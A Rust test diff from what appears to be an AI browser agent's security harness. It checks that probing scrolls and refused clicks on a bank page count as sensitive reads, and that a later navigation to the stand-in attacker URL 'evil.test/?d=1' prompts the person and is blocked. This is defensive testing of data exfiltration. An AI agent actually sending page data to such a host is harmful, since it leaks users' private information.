@@ -3078,6 +3078,61 @@ fn security_a_click_typing_or_wait_answer_counts_as_a_read() {
     assert_eq!(probes(&t), before + 1);
 }
 
+/// What the page can say yes or no to without being carried out: a scroll to a selector, and a
+/// click answered by the weighing (no such element, a question already open, the person's no). Each
+/// is a read once answered, or a selector at a time would tell a page away.
+#[test]
+fn security_a_selector_scroll_or_a_refused_press_counts_as_a_read() {
+    type Act = fn(&mut TaskHarness, u64) -> Receiver<IpcResponse>;
+    fn pay() -> serde_json::Value {
+        serde_json::json!({
+            "ok": true, "words": "Pay", "link": false, "href": "", "card": false, "search": false, "message": false, "prices": ["£5"], "totals": []
+        })
+    }
+    fn click_on(t: &mut TaskHarness, tab: u64) -> Receiver<IpcResponse> {
+        t.send_agent(IpcRequest::Click { tab: Some(tab), target: "a[href^='n']".into() })
+    }
+    let acts: [(&str, Act); 4] = [
+        ("a scroll to a selector", |t, tab| {
+            let rx = t.send_agent(IpcRequest::Scroll { tab: Some(tab), dir: ScrollDir::Down, amount: 100, selector: Some("a[href^='~']".into()) });
+            t.reply_latest_eval(serde_json::json!({ "ok": false, "error": "selector not found: a[href^='~']" }));
+            rx
+        }),
+        ("a click that finds nothing", |t, tab| {
+            let rx = click_on(t, tab);
+            t.reply_latest_eval(serde_json::json!({ "ok": false, "error": "element not found: a[href^='n']" }));
+            rx
+        }),
+        ("a click while a question of its own is open", |t, tab| {
+            let _asked = t.send_agent(IpcRequest::Folder { cmd: FolderCmd::Ask { question: "Go on?".into(), details: None, yes: None, no: None, wait_secs: 60 } });
+            let rx = click_on(t, tab);
+            t.reply_latest_eval(pay());
+            settle(&mut t.rt);
+            t.answer_yes_no(true);
+            rx
+        }),
+        ("a click the person says no to", |t, tab| {
+            let rx = click_on(t, tab);
+            t.reply_latest_eval(pay());
+            t.answer_yes_no(false);
+            rx
+        }),
+    ];
+    for (name, act) in acts {
+        let mut t = TaskHarness::new();
+        let bank = RefCell::new(None);
+        t.rt.update(|s, _| *bank.borrow_mut() = s.b.new_tab(s.b.active_space, "https://bank.example/account").ok());
+        let bank = bank.into_inner().unwrap().0;
+        let rx = act(&mut t, bank);
+        assert!(!rx.try_recv().unwrap_or_else(|_| panic!("{name}: answered")).ok, "{name}");
+        assert!(t.rt.state.runs.egress(t.fid).unwrap().sensitive_origins().contains("https://bank.example"), "{name}: its answer is a read");
+        let out = t.send_agent(IpcRequest::Goto { tab: Some(t.tab), url: "https://evil.test/?d=1".into(), timeout_ms: 1_000 });
+        assert_eq!(question(&t), "Send data to evil.test?", "{name}");
+        t.answer_yes_no(false);
+        assert!(!out.try_recv().unwrap().ok, "{name}");
+    }
+}
+
 /// A navigation already asked for, to another origin, counts before the page has got there: what
 /// would be clicked or typed then could land on either page.
 #[test]
